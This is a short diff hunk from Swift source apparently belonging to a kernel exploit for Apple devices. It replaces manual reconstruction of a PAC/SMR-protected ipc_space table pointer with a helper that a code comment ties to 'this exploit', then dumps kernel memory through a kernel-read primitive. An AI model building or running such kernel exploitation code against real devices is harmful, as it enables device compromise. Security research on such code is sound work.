@@ -298,8 +298,10 @@ final class AGXUATProbe {
         // is_table is PAC'd/SMR with the same low-32 preservation; the high 32
         // bits are the ipc_space zone prefix.
         let tableRaw = kread64(space &+ UInt64(off_ipc_space_is_table))
-        let table = (space & 0xffffffff00000000) | (tableRaw & 0xffffffff & ~0x7)
-        emit(String(format: "DIAG: is_table raw=0x%llx reconstructed=0x%llx", tableRaw, table))
+        // ds_kreadsmrptr implements the SMR/PAC pointer scheme (smr_base,
+        // t1sz_boot) used by this exploit; do not hand-roll it.
+        let table = ds_kreadsmrptr(space &+ UInt64(off_ipc_space_is_table))
+        emit(String(format: "DIAG: is_table raw=0x%llx smr=0x%llx", tableRaw, table))
         guard isKernelPtr(table) else { emit("DIAG: table not kernel"); return }
         d = ""; k = 0
         while k < 0x40 { d += String(format: " %llx", kread64(table &+ k)); k += 8 }
